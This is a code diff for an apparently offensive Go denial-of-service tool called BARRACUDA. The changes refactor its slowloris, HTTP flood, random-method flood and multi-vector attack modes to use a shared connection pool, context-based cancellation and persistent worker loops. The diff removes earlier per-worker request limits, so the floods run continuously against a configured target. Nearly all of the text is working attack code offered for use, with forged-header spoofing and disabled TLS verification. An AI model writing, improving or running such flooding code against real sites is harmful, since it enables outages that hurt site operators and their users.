@@ -8,6 +8,7 @@ package main
 */
 
 import (
+	"context"
 	"crypto/tls"
 	"flag"
 	"fmt"
@@ -50,6 +51,13 @@ type Config struct {
 	StealthMode   bool
 	AdaptiveRate  bool
 }
+
+// Global shared HTTP transport and client
+var (
+	sharedTransport *http.Transport
+	sharedClient    *http.Client
+	clientInitOnce  sync.Once
+)
 
 // Attack statistics
 type Stats struct {
@@ -129,23 +137,37 @@ func main() {
 
 	stats.StartTime = time.Now()
 
+	// Initialize shared HTTP client
+	initSharedClient()
+
 	// Setup signal handling
 	ctlc := make(chan os.Signal, 1)
 	signal.Notify(ctlc, syscall.SIGINT, syscall.SIGTERM)
 
+	// Create context with timeout
+	ctx, cancel := context.WithCancel(context.Background())
+	if config.Duration > 0 {
+		ctx, cancel = context.WithTimeout(context.Background(), config.Duration)
+	}
+	defer cancel()
+
 	// Start attack
-	go startAttack()
+	go startAttack(ctx)
 
 	// Start monitoring
 	go monitorStats()
 
-	// Wait for signal or duration
+	// Wait for signal or context cancellation
 	select {
 	case <-ctlc:
 		fmt.Println("\n-- Attack interrupted by user --")
-	case <-time.After(config.Duration):
+		cancel()
+	case <-ctx.Done():
 		fmt.Println("\n-- Attack completed (duration reached) --")
 	}
+
+	// Give goroutines time to cleanup
+	time.Sleep(500 * time.Millisecond)
 
 	printFinalStats()
 }
@@ -198,7 +220,30 @@ func validateConfig() error {
 	return nil
 }
 
-func startAttack() {
+// Initialize shared HTTP client with proper connection pooling
+func initSharedClient() {
+	clientInitOnce.Do(func() {
+		sharedTransport = &http.Transport{
+			TLSClientConfig: &tls.Config{
+				InsecureSkipVerify: !config.SSLVerify,
+			},
+			MaxIdleConns:        200,
+			MaxIdleConnsPerHost: 200,
+			IdleConnTimeout:     90 * time.Second,
+			DisableKeepAlives:   !config.KeepAlive,
+			MaxConnsPerHost:     500,
+			DisableCompression:  true,
+			ForceAttemptHTTP2:   false,
+		}
+
+		sharedClient = &http.Client{
+			Timeout:   config.Timeout,
+			Transport: sharedTransport,
+		}
+	})
+}
+
+func startAttack(ctx context.Context) {
 	fmt.Printf("-- BARRACUDA Attack Started --\n")
 	fmt.Printf("Target: %s\n", config.Site)
 	fmt.Printf("Mode: %s\n", config.AttackMode)
@@ -209,76 +254,87 @@ func startAttack() {
 	var wg sync.WaitGroup
 	rateLimiter := createRateLimiter(config.RateLimit)
 
-	for {
+	// Create worker pool
+	numWorkers := 10
+	if config.RateLimit > 0 && config.RateLimit < numWorkers {
+		numWorkers = config.RateLimit
+	}
+
+	for i := 0; i < numWorkers; i++ {
 		wg.Add(1)
-		go func() {
+		go func(workerID int) {
 			defer wg.Done()
 
-			if rateLimiter != nil {
-				<-rateLimiter.C
-			}
+			for {
+				select {
+				case <-ctx.Done():
+					return
+				default:
+					if rateLimiter != nil {
+						<-rateLimiter.C
+					}
 
-			switch config.AttackMode {
-			case "slowloris":
-				slowLorisAttack()
-			case "httpflood":
-				httpFloodAttack()
-			case "random":
-				randomAttack()
-			case "multivector":
-				multiVectorAttack()
-			default:
-				standardAttack()
+					switch config.AttackMode {
+					case "slowloris":
+						slowLorisAttack(ctx)
+					case "httpflood":
+						httpFloodAttack(ctx)
+					case "random":
+						randomAttack(ctx)
+					case "multivector":
+						multiVectorAttack(ctx)
+					default:
+						standardAttack(ctx)
+					}
+				}
 			}
-		}()
-
-		// Small delay to prevent overwhelming
-		time.Sleep(time.Millisecond * 10)
+		}(i)
 	}
+
+	wg.Wait()
 }
 
-func standardAttack() {
-	client := createHTTPClient()
-
-	// Check if we should stop based on duration
-	if config.Duration > 0 {
-		time.AfterFunc(config.Duration, func() {
-			// Signal to stop the attack
-			return
-		})
-	}
+func standardAttack(ctx context.Context) {
+	client := getSharedClient()
 
 	for {
-		req, err := createRequest("GET", config.Site, config.Data)
-		if err != nil {
-			atomic.AddInt64(&stats.RequestsFailed, 1)
-			continue
+		select {
+		case <-ctx.Done():
+			return
+		default:
+			req, err := createRequest("GET", config.Site, config.Data)
+			if err != nil {
+				atomic.AddInt64(&stats.RequestsFailed, 1)
+				time.Sleep(time.Millisecond * 1)
+				continue
+			}
+
+			req = req.WithContext(ctx)
+
+			resp, err := client.Do(req)
+			if err != nil {
+				atomic.AddInt64(&stats.RequestsFailed, 1)
+				time.Sleep(time.Millisecond * 1)
+				continue
+			}
+
+			atomic.AddInt64(&stats.RequestsSent, 1)
+			atomic.AddInt64(&stats.BytesSent, int64(len(config.Data)))
+
+			if resp != nil && resp.Body != nil {
+				resp.Body.Close()
+			}
+
+			stats.mu.Lock()
+			stats.LastRequestTime = time.Now()
+			stats.mu.Unlock()
+
+			time.Sleep(time.Millisecond * 1)
 		}
-
-		resp, err := client.Do(req)
-		if err != nil {
-			atomic.AddInt64(&stats.RequestsFailed, 1)
-			continue
-		}
-
-		atomic.AddInt64(&stats.RequestsSent, 1)
-		atomic.AddInt64(&stats.BytesSent, int64(len(config.Data)))
-
-		if resp != nil {
-			resp.Body.Close()
-		}
-
-		stats.mu.Lock()
-		stats.LastRequestTime = time.Now()
-		stats.mu.Unlock()
-
-		// Small delay to prevent overwhelming
-		time.Sleep(time.Millisecond * 1)
 	}
 }
 
-func slowLorisAttack() {
-	// Improved SlowLoris implementation with connection pooling
+func slowLorisAttack(ctx context.Context) {
 	u, _ := url.Parse(config.Site)
 	port := "80"
 	if u.Scheme == "https" {
@@ -289,104 +345,130 @@ func slowLorisAttack() {
 	}
 
 	target := u.Hostname()
+	address := target + ":" + port
 
 	// Create multiple connections for SlowLoris
 	numConnections := 50
-	connections := make([]net.Conn, 0, numConnections)
+	connections := make([]net.Conn, numConnections)
+	connectionMu := sync.Mutex{}
 
 	// Establish initial connections
 	for i := 0; i < numConnections; i++ {
-		conn, err := net.Dial("tcp", target+":"+port)
+		select {
+		case <-ctx.Done():
+			return
+		default:
+		}
+
+		conn, err := net.DialTimeout("tcp", address, 5*time.Second)
 		if err != nil {
 			continue
+		}
+
+		// Set keep-alive
+		if tcpConn, ok := conn.(*net.TCPConn); ok {
+			tcpConn.SetKeepAlive(true)
+			tcpConn.SetKeepAlivePeriod(30 * time.Second)
 		}
 
 		// Send initial request
 		request := fmt.Sprintf("GET / HTTP/1.1\r\nHost: %s\r\n", target)
 		conn.Write([]byte(request))
 
-		connections = append(connections, conn)
-
-		// Small delay between connections
+		connections[i] = conn
 		time.Sleep(time.Millisecond * 100)
 	}
 
 	// Keep connections alive with partial headers
+	ticker := time.NewTicker(10 * time.Second)
+	defer ticker.Stop()
+
 	for {
-		for i, conn := range connections {
-			if conn == nil {
+		select {
+		case <-ctx.Done():
+			// Cleanup connections
+			connectionMu.Lock()
+			for i, conn := range connections {
+				if conn != nil {
+					conn.Close()
+					connections[i] = nil
+				}
+			}
+			connectionMu.Unlock()
+			return
+		case <-ticker.C:
+			connectionMu.Lock()
+			for i, conn := range connections {
+				if conn == nil {
+					// Try to reconnect
+					newConn, err := net.DialTimeout("tcp", address, 5*time.Second)
+					if err == nil {
+						if tcpConn, ok := newConn.(*net.TCPConn); ok {
+							tcpConn.SetKeepAlive(true)
+							tcpConn.SetKeepAlivePeriod(30 * time.Second)
+						}
+						request := fmt.Sprintf("GET / HTTP/1.1\r\nHost: %s\r\n", target)
+						newConn.Write([]byte(request))
+						connections[i] = newConn
+						atomic.AddInt64(&stats.RequestsSent, 1)
+					}
+					continue
+				}
+
+				// Send partial header
+				partialHeader := fmt.Sprintf("X-a%d: b\r\n", rand.Intn(1000))
+				_, err := conn.Write([]byte(partialHeader))
+
+				if err != nil {
+					// Connection lost
+					conn.Close()
+					connections[i] = nil
+				} else {
+					atomic.AddInt64(&stats.RequestsSent, 1)
+				}
+			}
+			connectionMu.Unlock()
+		}
+	}
+}
+
+func httpFloodAttack(ctx context.Context) {
+	client := getSharedClient()
+
+	for {
+		select {
+		case <-ctx.Done():
+			return
+		default:
+			req, err := createRequest("GET", config.Site, "")
+			if err != nil {
+				atomic.AddInt64(&stats.RequestsFailed, 1)
+				time.Sleep(time.Millisecond * 1)
 				continue
 			}
 
-			// Send partial header
-			partialHeader := fmt.Sprintf("X-a%d: b\r\n", rand.Intn(1000))
-			_, err := conn.Write([]byte(partialHeader))
+			req = req.WithContext(ctx)
 
+			resp, err := client.Do(req)
 			if err != nil {
-				// Connection lost, try to reconnect
-				conn.Close()
-				connections[i] = nil
-
-				// Attempt to create new connection
-				newConn, err := net.Dial("tcp", target+":"+port)
-				if err == nil {
-					request := fmt.Sprintf("GET / HTTP/1.1\r\nHost: %s\r\n", target)
-					newConn.Write([]byte(request))
-					connections[i] = newConn
-				}
+				atomic.AddInt64(&stats.RequestsFailed, 1)
+				time.Sleep(time.Millisecond * 1)
+				continue
 			}
 
-			// Update statistics
 			atomic.AddInt64(&stats.RequestsSent, 1)
-		}
 
-		// Wait before sending next partial headers
-		time.Sleep(time.Second * 10)
-	}
-}
-
-func httpFloodAttack() {
-	// Improved HTTP Flood implementation with connection pooling
-	client := createHTTPClient()
-
-	// Create multiple workers for HTTP flood
-	numWorkers := 20
-	var wg sync.WaitGroup
-
-	for worker := 0; worker < numWorkers; worker++ {
-		wg.Add(1)
-		go func(workerID int) {
-			defer wg.Done()
-
-			for i := 0; i < 100; i++ {
-				req, err := createRequest("GET", config.Site, "")
-				if err != nil {
-					continue
-				}
-
-				resp, err := client.Do(req)
-				if err != nil {
-					atomic.AddInt64(&stats.RequestsFailed, 1)
-					continue
-				}
-
-				atomic.AddInt64(&stats.RequestsSent, 1)
-
-				if resp != nil {
-					resp.Body.Close()
-				}
-
-				time.Sleep(time.Millisecond * 10)
+			if resp != nil && resp.Body != nil {
+				resp.Body.Close()
 			}
-		}(worker)
-	}
 
-	wg.Wait()
+			time.Sleep(time.Millisecond * 1)
+		}
+	}
 }
 
-func randomAttack() {
-	// Improved Random Attack implementation with multiple methods
-	client := createHTTPClient()
+func randomAttack(ctx context.Context) {
+	client := getSharedClient()
 
 	methods := []string{"GET", "POST", "HEAD", "PUT", "DELETE"}
 	userAgents := []string{
@@ -397,71 +479,64 @@ func randomAttack() {
 		"Mozilla/5.0 (Android 11; Mobile) Gecko/89.0 Firefox/89.0",
 	}
 
-	// Create multiple workers for random attack
-	numWorkers := 15
-	var wg sync.WaitGroup
+	for {
+		select {
+		case <-ctx.Done():
+			return
+		default:
+			method := methods[rand.Intn(len(methods))]
+			userAgent := userAgents[rand.Intn(len(userAgents))]
 
-	for worker := 0; worker < numWorkers; worker++ {
-		wg.Add(1)
-		go func(workerID int) {
-			defer wg.Done()
-
-			for i := 0; i < 50; i++ {
-				method := methods[rand.Intn(len(methods))]
-				userAgent := userAgents[rand.Intn(len(userAgents))]
-
-				req, err := createRequest(method, config.Site, "")
-				if err != nil {
-					continue
-				}
-
-				// Set random user agent
-				req.Header.Set("User-Agent", userAgent)
-
-				resp, err := client.Do(req)
-				if err != nil {
-					atomic.AddInt64(&stats.RequestsFailed, 1)
-					continue
-				}
-
-				atomic.AddInt64(&stats.RequestsSent, 1)
-
-				if resp != nil {
-					resp.Body.Close()
-				}
-
-				time.Sleep(time.Millisecond * 20)
+			req, err := createRequest(method, config.Site, "")
+			if err != nil {
+				atomic.AddInt64(&stats.RequestsFailed, 1)
+				time.Sleep(time.Millisecond * 1)
+				continue
 			}
-		}(worker)
-	}
 
-	wg.Wait()
+			req = req.WithContext(ctx)
+			req.Header.Set("User-Agent", userAgent)
+
+			resp, err := client.Do(req)
+			if err != nil {
+				atomic.AddInt64(&stats.RequestsFailed, 1)
+				time.Sleep(time.Millisecond * 1)
+				continue
+			}
+
+			atomic.AddInt64(&stats.RequestsSent, 1)
+
+			if resp != nil && resp.Body != nil {
+				resp.Body.Close()
+			}
+
+			time.Sleep(time.Millisecond * 1)
+		}
+	}
 }
 
-func multiVectorAttack() {
-	// Multi-vector attack implementation
-	// Combines multiple attack methods simultaneously
-
+func multiVectorAttack(ctx context.Context) {
 	fmt.Println("Starting Multi-Vector Attack...")
 
-	// Create channels for coordination
-	stopChan := make(chan bool)
+	var wg sync.WaitGroup
 
-	// Start different attack vectors in parallel
+	// Vector 1: Standard HTTP flood
+	wg.Add(1)
 	go func() {
-		// Vector 1: Standard HTTP flood
-		client := createHTTPClient()
+		defer wg.Done()
+		client := getSharedClient()
 		for {
 			select {
-			case <-stopChan:
+			case <-ctx.Done():
 				return
 			default:
 				req, err := createRequest("GET", config.Site, "")
 				if err == nil {
+					req = req.WithContext(ctx)
 					resp, err := client.Do(req)
 					if err == nil {
 						atomic.AddInt64(&stats.RequestsSent, 1)
-						if resp != nil {
+						if resp != nil && resp.Body != nil {
 							resp.Body.Close()
 						}
 					} else {
@@ -473,9 +548,11 @@ func multiVectorAttack() {
 		}
 	}()
 
+	// Vector 2: POST data flood
+	wg.Add(1)
 	go func() {
-		// Vector 2: POST data flood
-		client := createHTTPClient()
+		defer wg.Done()
+		client := getSharedClient()
 		payloads := []string{
 			"data=test&param=value",
 			"{\"key\":\"value\"}",
@@ -484,17 +561,18 @@ func multiVectorAttack() {
 
 		for {
 			select {
-			case <-stopChan:
+			case <-ctx.Done():
 				return
 			default:
 				payload := payloads[rand.Intn(len(payloads))]
 				req, err := createRequest("POST", config.Site, payload)
 				if err == nil {
+					req = req.WithContext(ctx)
 					resp, err := client.Do(req)
 					if err == nil {
 						atomic.AddInt64(&stats.RequestsSent, 1)
 						atomic.AddInt64(&stats.BytesSent, int64(len(payload)))
-						if resp != nil {
+						if resp != nil && resp.Body != nil {
 							resp.Body.Close()
 						}
 					} else {
@@ -506,9 +584,11 @@ func multiVectorAttack() {
 		}
 	}()
 
+	// Vector 3: Header manipulation
+	wg.Add(1)
 	go func() {
-		// Vector 3: Header manipulation
-		client := createHTTPClient()
+		defer wg.Done()
+		client := getSharedClient()
 		maliciousHeaders := []string{
 			"X-Forwarded-For: 127.0.0.1",
 			"X-Real-IP: 192.168.1.1",
@@ -517,11 +597,12 @@ func multiVectorAttack() {
 
 		for {
 			select {
-			case <-stopChan:
+			case <-ctx.Done():
 				return
 			default:
 				req, err := createRequest("GET", config.Site, "")
 				if err == nil {
+					req = req.WithContext(ctx)
 					header := maliciousHeaders[rand.Intn(len(maliciousHeaders))]
 					parts := strings.Split(header, ": ")
 					if len(parts) == 2 {
@@ -531,7 +612,7 @@ func multiVectorAttack() {
 					resp, err := client.Do(req)
 					if err == nil {
 						atomic.AddInt64(&stats.RequestsSent, 1)
-						if resp != nil {
+						if resp != nil && resp.Body != nil {
 							resp.Body.Close()
 						}
 					} else {
@@ -543,36 +624,7 @@ func multiVectorAttack() {
 		}
 	}()
 
-	// Run for specified duration
-	if config.Duration > 0 {
-		time.AfterFunc(config.Duration, func() {
-			close(stopChan)
-		})
-	}
-
-	// Wait for stop signal
-	<-stopChan
-}
-
-func createHTTPClient() *http.Client {
-	transport := &http.Transport{
-		TLSClientConfig: &tls.Config{
-			InsecureSkipVerify: !config.SSLVerify,
-		},
-		MaxIdleConns:        200,
-		MaxIdleConnsPerHost: 200,
-		IdleConnTimeout:     90 * time.Second,
-		DisableKeepAlives:   !config.KeepAlive,
-		// Connection pooling optimizations
-		MaxConnsPerHost:    500,
-		DisableCompression: true,  // Reduce CPU usage
-		ForceAttemptHTTP2:  false, // Use HTTP/1.1 for better compatibility
-	}
-
-	return &http.Client{
-		Timeout:   config.Timeout,
-		Transport: transport,
-	}
+	wg.Wait()
 }
 
 func createRequest(method, url, data string) (*http.Request, error) {
@@ -637,6 +689,14 @@ func createRateLimiter(rate int) *time.Ticker {
 	return time.NewTicker(time.Second / time.Duration(rate))
 }
 
+// Get or create shared HTTP client
+func getSharedClient() *http.Client {
+	clientInitOnce.Do(func() {
+		initSharedClient()
+	})
+	return sharedClient
+}
+
 func monitorStats() {
 	ticker := time.NewTicker(5 * time.Second)
 	defer ticker.Stop()
@@ -644,8 +704,11 @@ func monitorStats() {
 	for range ticker.C {
 		stats.mu.RLock()
 		duration := time.Since(stats.StartTime)
-		requestsPerSec := float64(stats.RequestsSent) / duration.Seconds()
-		bytesPerSec := float64(stats.BytesSent) / duration.Seconds()
+		var requestsPerSec, bytesPerSec float64
+		if duration.Seconds() > 0 {
+			requestsPerSec = float64(stats.RequestsSent) / duration.Seconds()
+			bytesPerSec = float64(stats.BytesSent) / duration.Seconds()
+		}
 		stats.mu.RUnlock()
 
 		fmt.Printf("\r[%s] Requests: %d | Failed: %d | RPS: %.2f | BPS: %.2f | Duration: %v",
@@ -661,9 +724,17 @@ func monitorStats() {
 func printFinalStats() {
 	stats.mu.RLock()
 	duration := time.Since(stats.StartTime)
-	requestsPerSec := float64(stats.RequestsSent) / duration.Seconds()
-	bytesPerSec := float64(stats.BytesSent) / duration.Seconds()
-	successRate := float64(stats.RequestsSent) / float64(stats.RequestsSent+stats.RequestsFailed) * 100
+	var requestsPerSec, bytesPerSec, successRate float64
+	
+	if duration.Seconds() > 0 {
+		requestsPerSec = float64(stats.RequestsSent) / duration.Seconds()
+		bytesPerSec = float64(stats.BytesSent) / duration.Seconds()
+	}
+	
+	total := stats.RequestsSent + stats.RequestsFailed
+	if total > 0 {
+		successRate = float64(stats.RequestsSent) / float64(total) * 100
+	}
 	stats.mu.RUnlock()
 
 	fmt.Println("\n\n-- Final Statistics --")
